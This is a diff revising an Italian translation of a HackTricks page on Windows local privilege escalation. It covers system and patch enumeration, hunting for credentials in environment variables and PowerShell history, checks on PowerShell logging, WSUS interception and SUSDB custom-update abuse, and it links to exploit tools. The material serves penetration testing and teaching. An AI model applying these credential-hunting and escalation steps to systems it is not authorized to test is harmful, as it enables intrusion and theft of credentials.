@@ -1,84 +1,84 @@
-# Escalatione dei privilegi locali di Windows
+# <span class="translation-source-anchor" id="windows-local-privilege-escalation"></span>Escalationi dei privilegi locali in Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
-### **Miglior tool per individuare vettori di escalation dei privilegi locali in Windows:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-windows-local-privilege-escalation-vectors-winpeas"></span>**Lo strumento migliore per individuare i vettori di escalation dei privilegi locali in Windows:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-Questa pagina raccoglie la metodologia generale di escalation dei privilegi in Windows tratta in diverse guide fondamentali.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Il flusso pratico di enumerazione si basa anche su workshop e checklist della community.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Il materiale storico sugli attacchi include la presentazione di DerbyCon sull'escalation dei privilegi in Windows.<sup>[[5]](#references)</sup>
+Questa pagina riunisce le metodologie generali per l'escalation dei privilegi in Windows tratte da diverse guide fondamentali.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Il flusso pratico di enumerazione si basa anche su workshop e checklist della community.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Il materiale storico sugli attacchi include la presentazione di DerbyCon sull'escalation dei privilegi in Windows.<sup>[[5]](#references)</sup>
 
-Per un ripasso conciso, consulta la [checklist per l'escalation dei privilegi locali](../checklist-windows-privilege-escalation.md).
+Per una revisione sintetica, consulta la [checklist per l'escalation dei privilegi locali](../checklist-windows-privilege-escalation.md).
 
-## Teoria iniziale di Windows
+## <span class="translation-source-anchor" id="initial-windows-theory"></span>Teoria iniziale su Windows
 
-### Token di accesso
+### <span class="translation-source-anchor" id="access-tokens"></span>Token di accesso
 
-**Se non sai cosa sono i token di accesso di Windows, leggi la seguente pagina prima di continuare:**
+**Se non sai cosa sono i token di accesso di Windows, leggi la pagina seguente prima di continuare:**
 
 
 {{#ref}}
 access-tokens.md
 {{#endref}}
 
-### ACL - DACL/SACL/ACE
+### <span class="translation-source-anchor" id="acls---daclssaclsaces"></span>ACL: DACL/SACL/ACE
 
-**Per ulteriori informazioni su ACL - DACL/SACL/ACE, consulta la seguente pagina:**
+**Per ulteriori informazioni sulle ACL (DACL/SACL/ACE), consulta la pagina seguente:**
 
 
 {{#ref}}
 acls-dacls-sacls-aces.md
 {{#endref}}
 
-### Livelli di integrità
+### <span class="translation-source-anchor" id="integrity-levels"></span>Livelli di integrità
 
-**Se non sai cosa sono i livelli di integrità in Windows, leggi la seguente pagina prima di continuare:**
+**Se non sai cosa sono i livelli di integrità in Windows, leggi la pagina seguente prima di continuare:**
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-## Controlli di sicurezza di Windows
+## <span class="translation-source-anchor" id="windows-security-controls"></span>Controlli di sicurezza di Windows
 
-In Windows ci sono diversi elementi che potrebbero **impedirti di enumerare il sistema**, eseguire eseguibili o persino **rilevare le tue attività**. Prima di iniziare l'enumerazione per l'escalation dei privilegi, dovresti **leggere** la seguente **pagina** e **passare in rassegna** tutti questi **meccanismi di difesa**:
+In Windows, diverse funzionalità possono **impedirti di enumerare il sistema**, eseguire file eseguibili o persino **rilevare le tue attività**. Prima di iniziare l'enumerazione per l'escalation dei privilegi, dovresti **leggere** la **pagina** seguente ed **enumerare** tutti questi **meccanismi di** **difesa** :
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/
 {{#endref}}
 
-L'accesso fisico può anche trasformare una modifica offline della UEFI NVRAM in una catena di attacchi che usa DMA pre-boot e patch della memoria Windows `SYSTEM`:
+L'accesso fisico può anche consentire di trasformare una modifica offline della NVRAM UEFI in una catena che sfrutta il DMA pre-avvio e modifica la memoria `SYSTEM` di Windows:
 
 {{#ref}}
 ../../hardware-physical-access/firmware-analysis/uefi-ifr-nvram-security-setting-patching.md
 {{#endref}}
 
-### Protezione amministratore / elevazione silenziosa di UIAccess
+### <span class="translation-source-anchor" id="admin-protection--uiaccess-silent-elevation"></span>Protezione amministratore / elevazione silenziosa di UIAccess
 
-I processi UIAccess avviati tramite `RAiLaunchAdminProcess` possono essere sfruttati per ottenere High IL senza prompt, aggirando i controlli secure-path di AppInfo. Consulta qui il flusso dedicato per aggirare UIAccess/Admin Protection:
+I processi UIAccess avviati tramite `RAiLaunchAdminProcess` possono essere sfruttati per raggiungere un livello di integrità elevato senza prompt, aggirando i controlli del percorso sicuro di AppInfo. Consulta qui la procedura dedicata per aggirare UIAccess/Protezione amministratore:
 
 {{#ref}}
 uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-La propagazione delle chiavi di registro di accessibilità nel Secure Desktop può essere sfruttata per scrivere arbitrariamente nel registro come SYSTEM (RegPwn):<sup>[[18]](#references)</sup>
+La propagazione delle impostazioni del Registro di accessibilità del desktop sicuro può essere sfruttata per scrivere arbitrariamente nel Registro come SYSTEM (RegPwn):<sup>[[18]](#references)</sup>
 
 {{#ref}}
 secure-desktop-accessibility-registry-propagation-regpwn.md
 {{#endref}}
 
-Le versioni recenti di Windows hanno introdotto anche un vettore LPE **SMB su porta arbitraria**, in cui un'autenticazione NTLM locale con privilegi viene riflessa su una connessione TCP SMB riutilizzata:
+Le versioni recenti di Windows hanno introdotto anche un vettore di escalation dei privilegi locali tramite **SMB su una porta arbitraria** , in cui un'autenticazione NTLM locale con privilegi elevati viene riflessa su una connessione TCP SMB riutilizzata:
 
 {{#ref}}
 local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
-## Informazioni di sistema
+## <span class="translation-source-anchor" id="system-info"></span>Informazioni di sistema
 
-Per l'inventario locale da una sessione PowerShell esistente, consulta [Enumerazione di Windows con .NET](../basic-powershell-for-pentesters/dotnet-enumeration.md). Questi esempi integrano i controlli riportati di seguito senza avviare eseguibili di enumerazione separati.
+Per inventariare il sistema localmente da una sessione PowerShell esistente, consulta [Enumerazione di Windows con .NET](../basic-powershell-for-pentesters/dotnet-enumeration.md). Questi esempi integrano i controlli seguenti senza avviare eseguibili di enumerazione separati.
 
-### Enumerazione delle informazioni sulla versione
+### <span class="translation-source-anchor" id="version-info-enumeration"></span>Enumerazione delle informazioni sulla versione
 
-Verifica se la versione di Windows presenta vulnerabilità note (controlla anche le patch applicate).
+Verifica se la versione di Windows presenta vulnerabilità note (controlla anche le patch installate).
 
 ```bash
 systeminfo
@@ -93,9 +93,9 @@ Get-WmiObject -query 'select * from win32_quickfixengineering' | foreach {$_.hot
 Get-Hotfix -description "Security update" #List only "Security Update" patches
 ```
 
-### Exploit basati sulla versione
+### <span class="translation-source-anchor" id="version-exploits"></span>Exploits per versione
 
-Questo [sito](https://msrc.microsoft.com/update-guide/vulnerability) è utile per cercare informazioni dettagliate sulle vulnerabilità di sicurezza Microsoft. Questo database contiene oltre 4.700 vulnerabilità di sicurezza, a dimostrazione della **massiccia superficie di attacco** offerta da un ambiente Windows.
+Questo [sito](https://msrc.microsoft.com/update-guide/vulnerability) è utile per cercare informazioni dettagliate sulle vulnerabilità di sicurezza Microsoft. Questo database contiene più di 4.700 vulnerabilità di sicurezza, a dimostrazione dell'**ampia superficie di attacco** esposta da un ambiente Windows.
 
 **Sul sistema**
 
@@ -103,13 +103,13 @@ Questo [sito](https://msrc.microsoft.com/update-guide/vulnerability) è utile pe
 - _post/multi/recon/local_exploit_suggester_
 - [_watson_](https://github.com/rasta-mouse/Watson)
 - [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas include watson)_
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — inventaria la build del sistema operativo, gli aggiornamenti installati e i candidati selezionati dagli advisory; verifica il prodotto esatto e gli aggiornamenti sostitutivi prima di considerare applicabile un risultato.
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — rileva la build del sistema operativo, gli aggiornamenti installati e i possibili advisory pertinenti; verifica il prodotto esatto e gli aggiornamenti che sostituiscono quelli precedenti prima di considerare applicabile un risultato.
 
-Per un exploit locale specifico per una versione, controlla l'**architettura del processo in esecuzione** oltre a quella del sistema operativo. Su Windows a 64 bit, un processo a 32 bit è soggetto al [reindirizzamento del file system WOW64](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector): `%windir%\System32` di solito rimanda alla directory di sistema a 32 bit, mentre `%windir%\Sysnative` consente a quel processo di accedere alla directory di sistema nativa. Questo alias non è disponibile per un processo a 64 bit. Una build del sistema operativo o un candidato per una KB mancante non dimostra che il sistema sia vulnerabile; confronta la build in esecuzione, gli aggiornamenti installati o sostitutivi, l'architettura del processo e i prerequisiti dell'exploit con il [bollettino di sicurezza Microsoft](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) relativo al problema specifico.
+Per un exploit locale specifico per versione, controlla l'**architettura del processo in esecuzione** oltre a quella del sistema operativo. Su Windows a 64 bit, un processo a 32 bit è soggetto al [reindirizzamento del file system WOW64](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector): `%windir%\System32` di solito corrisponde alla directory di sistema a 32 bit, mentre `%windir%\Sysnative` consente a quel processo di accedere alla directory di sistema nativa. L'alias non è disponibile per un processo a 64 bit. Una build del sistema operativo o un possibile aggiornamento KB mancante non dimostrano che la vulnerabilità sia sfruttabile; confronta la build in esecuzione, gli aggiornamenti installati o quelli che li sostituiscono, l'architettura del processo, e i prerequisiti dell'exploit con il [bollettino di sicurezza Microsoft](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) relativo al problema specifico.
 
-Per un esempio di corruzione della memoria di un servizio, vedi gli [offset dell'area ring della memoria condivisa controllati dal client per MIDI](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions). Gli offset dello stack pubblicati si applicano solo alla build testata; ottenere `LOCAL SERVICE` è distinto dal successivo passaggio a `SYSTEM` tramite [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md).<sup>[[44]](#references)</sup>
+Per un esempio di corruzione della memoria di un servizio, consulta gli [offset dell'anello di memoria condivisa MIDI controllati dal client](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions). Gli offset dello stack pubblicati si applicano solo alla build testata; ottenere `LOCAL SERVICE` è distinto dal successivo passaggio [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) per ottenere `SYSTEM`.<sup>[[44]](#references)</sup>
 
-**In locale con informazioni di sistema**
+**In locale con le informazioni di sistema**
 
 - [https://github.com/AonCyberLabs/Windows-Exploit-Suggester](https://github.com/AonCyberLabs/Windows-Exploit-Suggester)
 - [https://github.com/bitsadmin/wesng](https://github.com/bitsadmin/wesng)
@@ -120,9 +120,9 @@ Per un esempio di corruzione della memoria di un servizio, vedi gli [offset dell
 - [https://github.com/abatchy17/WindowsExploits](https://github.com/abatchy17/WindowsExploits)
 - [https://github.com/SecWiki/windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits)
 
-### Ambiente
+### <span class="translation-source-anchor" id="environment"></span>Ambiente
 
-Ci sono credenziali o informazioni juicy salvate nelle variabili d'ambiente?
+Sono state salvate credenziali o informazioni utili nelle variabili d'ambiente?
 
 ```bash
 set
@@ -130,7 +130,7 @@ dir env:
 Get-ChildItem Env: | ft Key,Value -AutoSize
 ```
 
-### Cronologia di PowerShell
+### <span class="translation-source-anchor" id="powershell-history"></span>Cronologia di PowerShell
 
 ```bash
 ConsoleHost_history #Find the PATH where is saved
@@ -142,11 +142,11 @@ cat (Get-PSReadlineOption).HistorySavePath
 cat (Get-PSReadlineOption).HistorySavePath | sls passw
 ```
 
-Un [profilo PowerShell](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) scrivibile è un vettore separato per l'esecuzione all'avvio; verifica se un utente con privilegi maggiori carica effettivamente quel profilo prima di considerarlo un'escalation.
+Un [profilo di PowerShell](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) scrivibile è un possibile punto di esecuzione all'avvio distinto; prima di considerarlo un'escalation, verifica che un utente con privilegi maggiori carichi effettivamente quel profilo.
 
-### File di trascrizione di PowerShell
+### <span class="translation-source-anchor" id="powershell-transcript-files"></span>File di trascrizione di PowerShell
 
-Puoi scoprire come abilitarla qui: [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/)
+Scopri come attivare questa funzionalità in [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/)
 
 ```bash
 #Check is enable in the registry
@@ -161,13 +161,13 @@ Start-Transcript -Path "C:\transcripts\transcript0.txt" -NoClobber
 Stop-Transcript
 ```
 
-`C:\Transcripts` è solo un esempio. [La policy di trascrizione di PowerShell](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) scrive normalmente nella cartella Documents di ciascun utente, ma un'impostazione `OutputDirectory` o `Start-Transcript -OutputDirectory` può reindirizzare i file a una cartella condivisa o nascosta. Prima di esaminare una trascrizione, verifica il percorso di output effettivo e le ACL del file: potrebbe contenere argomenti dei comandi e output, incluse credenziali. Una trascrizione leggibile è solo un indizio, a meno che il suo contenuto non riveli un'identità con privilegi superiori utilizzabile e tale identità non possa accedere nel contesto pertinente.
+`C:\Transcripts` è solo un esempio. I criteri di [trascrizione di PowerShell](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) scrivono normalmente nella cartella Documenti di ciascun utente, ma un'impostazione `OutputDirectory` o `Start-Transcript -OutputDirectory` può reindirizzare i file a una cartella condivisa o nascosta. Prima di esaminare una trascrizione, controlla il percorso di output effettivo e le ACL del file: potrebbe contenere argomenti e output dei comandi, comprese credenziali. Una trascrizione leggibile è un indizio solo quando il suo contenuto rivela un’identità con privilegi superiori utilizzabile e tale identità può accedere nel contesto pertinente.
 
-### PowerShell Module Logging
+### <span class="translation-source-anchor" id="powershell-module-logging"></span>Registrazione dei moduli di PowerShell
 
-Vengono registrati i dettagli delle esecuzioni della pipeline di PowerShell, inclusi i comandi eseguiti, le invocazioni dei comandi e parti degli script. Tuttavia, potrebbero non essere acquisiti tutti i dettagli dell'esecuzione e i risultati dell'output.
+Vengono registrati i dettagli delle esecuzioni delle pipeline di PowerShell, inclusi i comandi eseguiti, le invocazioni dei comandi e parti degli script. Tuttavia, è possibile che non vengano acquisiti tutti i dettagli dell’esecuzione e i risultati dell’output.
 
-Per abilitarlo, segui le istruzioni nella sezione "Transcript files" della documentazione, scegliendo **"Module Logging"** invece di **"Powershell Transcription"**.
+Per abilitarla, segui le istruzioni nella sezione "File di trascrizione" della documentazione, scegliendo **"Registrazione dei moduli"** invece di **"Trascrizione di PowerShell"**.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
@@ -176,15 +176,15 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Module
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
 ```
 
-Per visualizzare gli ultimi 15 eventi dai log di PowerShell, puoi eseguire:
+Per visualizzare gli ultimi 15 eventi dei log di PowerShell, puoi eseguire:
 
 ```bash
 Get-WinEvent -LogName "windows Powershell" | select -First 15 | Out-GridView
 ```
 
-### PowerShell **Script Block Logging**
+### <span class="translation-source-anchor" id="powershell-script-block-logging"></span>PowerShell **Registrazione dei blocchi di script**
 
-Viene acquisito un registro completo delle attività e dell’intero contenuto dello script durante l’esecuzione, assicurando che ogni blocco di codice venga documentato mentre viene eseguito. Questo processo conserva una traccia di audit completa di ogni attività, utile per l’analisi forense e per esaminare comportamenti malevoli. Documentando tutte le attività al momento dell’esecuzione, fornisce informazioni dettagliate sul processo.
+Viene acquisito un registro completo delle attività e dell’intero contenuto dell’esecuzione dello script, assicurando che ogni blocco di codice venga documentato durante l’esecuzione. Questo processo conserva una traccia di controllo completa di ogni attività, utile per le analisi forensi e per analizzare i comportamenti dannosi. Documentando tutte le attività al momento dell’esecuzione, vengono forniti approfondimenti dettagliati sul processo.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
@@ -193,21 +193,21 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Script
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
 ```
 
-Gli eventi di logging per lo Script Block si trovano nel Visualizzatore eventi di Windows, al percorso: **Registri applicazioni e servizi > Microsoft > Windows > PowerShell > Operativo**.\
+Gli eventi di registrazione relativi ai blocchi di script si trovano nel Visualizzatore eventi di Windows nel percorso: **Registri applicazioni e servizi > Microsoft > Windows > PowerShell > Operativo**.\
 Per visualizzare gli ultimi 20 eventi, puoi usare:
 
 ```bash
 Get-WinEvent -LogName "Microsoft-Windows-Powershell/Operational" | select -first 20 | Out-Gridview
 ```
 
-### Impostazioni Internet
+### <span class="translation-source-anchor" id="internet-settings"></span>Impostazioni Internet
 
 ```bash
 reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 reg query "HKLM\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 ```
 
-### Unità
+### <span class="translation-source-anchor" id="drives"></span>Unità
 
 ```bash
 wmic logicaldisk get caption || fsutil fsinfo drives
@@ -217,25 +217,25 @@ Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| 
 
 ## WSUS
 
-Le indicazioni precedenti riassumevano il rischio come segue:
+Le indicazioni precedenti riassumevano il rischio nel modo seguente:
 
-È possibile compromettere il sistema se gli aggiornamenti vengono richiesti tramite http anziché http**S**.
+È possibile compromettere il sistema se gli aggiornamenti non vengono richiesti tramite http**S** , bensì tramite http.
 
-Un endpoint WSUS HTTP è un indizio da approfondire per verificare l'eventuale intercettazione dei metadati degli aggiornamenti. Lo sfruttamento dipende anche dal fatto che il client utilizzi quel server WSUS, dalla possibilità per un attaccante di intercettarne o controllarne il traffico e dai criteri di attendibilità e installazione degli aggiornamenti del client. Il solo URL non dimostra che sia possibile eseguire codice. [Microsoft consiglia TLS per i metadati WSUS](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
+Un endpoint WSUS HTTP è un indizio da approfondire per valutare l’intercettazione dei metadati degli aggiornamenti. Lo sfruttamento dipende anche dal fatto che il client utilizzi quel server WSUS, che un attaccante possa intercettarne o controllarne il traffico e dai criteri di attendibilità e installazione degli aggiornamenti del client. Il solo URL non dimostra che sia possibile eseguire codice. [Microsoft consiglia TLS per i metadati WSUS](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
 
-Per prima cosa, verifica se la rete utilizza WSUS per gli aggiornamenti senza SSL eseguendo il seguente comando in cmd:
+Per prima cosa, verifica se la rete utilizza un aggiornamento WSUS non SSL eseguendo il comando seguente in cmd:
 
 ```
 reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
 ```
 
-Oppure quanto segue in PowerShell:
+Oppure il comando seguente in PowerShell:
 
 ```
 Get-ItemProperty -Path HKLM:\Software\Policies\Microsoft\Windows\WindowsUpdate -Name "WUServer"
 ```
 
-Se ricevi una risposta come una di queste:
+Se ricevi una risposta come una delle seguenti:
 
 ```bash
 HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\WindowsUpdate
@@ -252,13 +252,13 @@ PSProvider   : Microsoft.PowerShell.Core\Registry
 
 E se `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` o `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` è uguale a `1`.
 
-La dichiarazione originale sull'applicabilità era:
+L’indicazione originale sull’applicabilità era:
 
-Quindi, **è sfruttabile.** Se l'ultimo valore del registro è uguale a 0, la voce WSUS verrà ignorata.
+Allora **è sfruttabile.** Se l’ultimo valore del registro è uguale a 0, la voce WSUS verrà ignorata.
 
-Quando `UseWUServer` è `1`, Windows Update usa il servizio intranet configurato. Questo conferma un prerequisito per il percorso di intercettazione HTTP, ma non dimostra che sia possibile intercettare il traffico, accettare aggiornamenti malevoli o installarli con privilegi elevati. Quando è `0`, questo specifico endpoint WSUS configurato non viene selezionato da tale criterio.
+Quando `UseWUServer` è `1`, Windows Update usa il servizio intranet configurato. Questo conferma un prerequisito per il percorso di intercettazione HTTP, ma non dimostra che siano possibili l’intercettazione, l’accettazione di aggiornamenti malevoli o un’installazione con privilegi elevati. Quando è `0`, questo specifico endpoint WSUS configurato non viene selezionato da tale criterio.
 
-Per sfruttare queste vulnerabilità puoi usare strumenti come [Wsuxploit](https://github.com/pimps/wsuxploit) e [pyWSUS ](https://github.com/GoSecure/pywsus): si tratta di script di exploit weaponized MiTM per iniettare aggiornamenti «fake» nel traffico WSUS non SSL.
+Per sfruttare queste vulnerabilità si possono usare strumenti come: [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus): si tratta di script di exploit armati MiTM per iniettare aggiornamenti «falsi» nel traffico WSUS non SSL.
 
 Leggi la ricerca qui:
 
@@ -268,28 +268,28 @@ CTX_WSUSpect_White_Paper (1).pdf
 
 **WSUS CVE-2020-1013**
 
-[**Leggi il report completo qui**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
-In sostanza, questo è il difetto sfruttato dal bug:
+[**Leggi qui il report completo**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
+In sostanza, questo è il difetto sfruttato da questo bug:
 
-> Se abbiamo la possibilità di modificare il proxy del nostro utente locale e Windows Update usa il proxy configurato nelle impostazioni di Internet Explorer, possiamo eseguire [PyWSUS](https://github.com/GoSecure/pywsus) localmente per intercettare il nostro traffico ed eseguire codice come utente con privilegi elevati sul nostro asset.
+> Se possiamo modificare il proxy dell’utente locale e Windows Update utilizza il proxy configurato nelle impostazioni di Internet Explorer, abbiamo quindi la possibilità di eseguire [PyWSUS](https://github.com/GoSecure/pywsus) localmente per intercettare il nostro traffico ed eseguire codice sul nostro dispositivo con i privilegi di un utente elevato.
 >
-> Inoltre, poiché il servizio WSUS usa le impostazioni dell'utente corrente, usa anche il relativo archivio certificati. Se generiamo un certificato autofirmato per il nome host WSUS e lo aggiungiamo all'archivio certificati dell'utente corrente, potremo intercettare il traffico WSUS sia HTTP sia HTTPS. WSUS non usa meccanismi simili a HSTS per implementare una convalida del tipo trust-on-first-use sul certificato. Se il certificato presentato è considerato attendibile dall'utente e ha il nome host corretto, il servizio lo accetterà.
+> Inoltre, poiché il servizio WSUS usa le impostazioni dell’utente corrente, utilizza anche il relativo archivio certificati. Se generiamo un certificato autofirmato per il nome host WSUS e lo aggiungiamo all’archivio certificati dell’utente corrente, potremo intercettare il traffico WSUS sia HTTP che HTTPS. WSUS non usa meccanismi simili a HSTS per implementare una convalida del certificato basata sul modello trust-on-first-use. Se il certificato presentato è considerato attendibile dall’utente e ha il nome host corretto, il servizio lo accetterà.
 
-Puoi sfruttare questa vulnerabilità usando lo strumento [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) (una volta rilasciato).
+Puoi sfruttare questa vulnerabilità con lo strumento [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) (una volta reso disponibile).
 
-### Aggiornamenti controllati dall'amministratore WSUS
+### <span class="translation-source-anchor" id="wsus-administrator-controlled-updates"></span>Aggiornamenti WSUS controllati dall’amministratore
 
-Esiste un percorso separato se l'identità corrente può **pubblicare e approvare** aggiornamenti su un server WSUS. Controlla l'appartenenza effettiva al gruppo `WSUS Administrators` del server e gli eventuali permessi WSUS delegati, quindi individua il gruppo di computer client che riceverebbe un aggiornamento approvato. [Microsoft richiede privilegi di WSUS Administrator per approvare gli aggiornamenti](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate) e [documenta la relazione di trust per la pubblicazione](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): i client devono considerare attendibile il certificato di firma usato per i contenuti pubblicati localmente. Prima di considerarlo un percorso di escalation, verifica che l'aggiornamento candidato sia firmato e accettato, applicabile al target e installato in un contesto con privilegi più elevati. Un valore HTTP `WUServer` o un nome di gruppo, da soli, non dimostrano che tali condizioni siano soddisfatte.
+Esiste un percorso distinto quando l’identità corrente può **pubblicare e approvare** aggiornamenti su un server WSUS. Verifica l’appartenenza effettiva al gruppo `WSUS Administrators` del server e le eventuali autorizzazioni WSUS delegate, quindi individua il gruppo di computer client che riceverebbe un aggiornamento approvato. [Microsoft richiede privilegi di amministratore WSUS per approvare gli aggiornamenti](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), e [documenta il rapporto di attendibilità per la pubblicazione](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): i client devono considerare attendibile il certificato di firma usato per i contenuti pubblicati localmente. Prima di considerare questo un percorso di escalation, verifica che l’aggiornamento candidato sia firmato e accettato, applicabile al bersaglio e installato in un contesto con privilegi più elevati. Un valore HTTP di `WUServer` o il solo nome di un gruppo non dimostra che tali condizioni siano soddisfatte.
 
-### Abuso degli aggiornamenti personalizzati di SUSDB: payload non firmati tramite `.txt`/`.esd`
+### <span class="translation-source-anchor" id="susdb-custom-update-abuse-unsigned-payloads-via-txtesd"></span>Abuso degli aggiornamenti personalizzati di SUSDB: payload non firmati tramite `.txt`/`.esd`
 
-Si tratta di una violazione di un confine di trust diversa dall'intercettazione di una connessione WSUS HTTP: il prerequisito è avere accesso sufficiente alle **stored procedure del database WSUS (`SUSDB`)** per pubblicare e approvare un aggiornamento personalizzato. Un possibile punto di accesso è il relay dell'account computer WSUS upstream verso un server MSSQL separato che ospita `SUSDB`; il prerequisito esatto dipende dalla distribuzione, quindi per prima cosa enumera i permessi `EXECUTE` invece di presumere di avere diritti di amministratore SQL.<sup>[[38]](#references)[[39]](#references)</sup>
+Si tratta di una violazione di un diverso confine di attendibilità rispetto all’intercettazione di una connessione WSUS HTTP: il prerequisito è avere accesso sufficiente alle **stored procedure del database WSUS (`SUSDB`)** per pubblicare e approvare un aggiornamento personalizzato. Un possibile percorso di accesso consiste nell’inoltrare l’account computer di un server WSUS upstream a un server MSSQL separato che ospita `SUSDB`; il prerequisito esatto dipende dalla distribuzione, quindi, prima di tutto, elenca le autorizzazioni `EXECUTE` invece di presumere che siano necessari i privilegi di amministratore SQL.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Per il percorso di attacco separato che inoltra l'autenticazione dei client WSUS da HTTP/8530 a LDAP, SMB o AD CS, consulta [Abuso di WSUS HTTP per NTLM relay](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8).
+Per il percorso di attacco distinto che inoltra l'autenticazione dei client WSUS da HTTP/8530 a LDAP, SMB o AD CS, vedi [Abuso di WSUS HTTP per il relay NTLM](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8).
 
-#### Verificare il relay al database esterno e i permessi sulle procedure
+#### <span class="translation-source-anchor" id="confirm-the-external-database-relay-and-procedure-rights"></span>Verificare i diritti di relay al database esterno e sulle procedure
 
-Nelle distribuzioni in cui WSUS usa un SQL Server esterno, verifica innanzitutto se l'account del server WSUS può autenticarsi al database e se il relay NTLM raggiunge quel listener. Il ruolo SQL del server può consentire l'accesso alle procedure di pubblicazione degli aggiornamenti anche quando le scritture dirette sulle tabelle sono negate; un `UPDATE` non riuscito su `SUSDB` non dimostra che la pubblicazione sia bloccata. In una sessione SQL autorizzata, esamina l'identità effettiva, l'appartenenza ai ruoli e i permessi sulle procedure prima di tentare un aggiornamento personalizzato.<sup>[[38]](#references)</sup>
+Negli ambienti in cui WSUS usa un SQL Server esterno, verifica innanzitutto se l'account del server WSUS può autenticarsi al database e se il relay NTLM raggiunge quel listener. Il ruolo SQL del server potrebbe consentire di eseguire procedure di pubblicazione degli aggiornamenti anche quando le scritture dirette nelle tabelle sono negate; un `UPDATE` non riuscito su `SUSDB` non dimostra che la pubblicazione sia bloccata. Prima di tentare un aggiornamento personalizzato, controlla l'identità effettiva, l'appartenenza ai ruoli e le autorizzazioni sulle procedure in una sessione SQL autorizzata.<sup>[[38]](#references)</sup>
 
 ```sql
 USE SUSDB;
@@ -301,21 +301,21 @@ SELECT * FROM sys.fn_my_permissions('dbo.spSetBatchURL', 'OBJECT');
 SELECT * FROM sys.fn_my_permissions('dbo.spDeployUpdate', 'OBJECT');
 ```
 
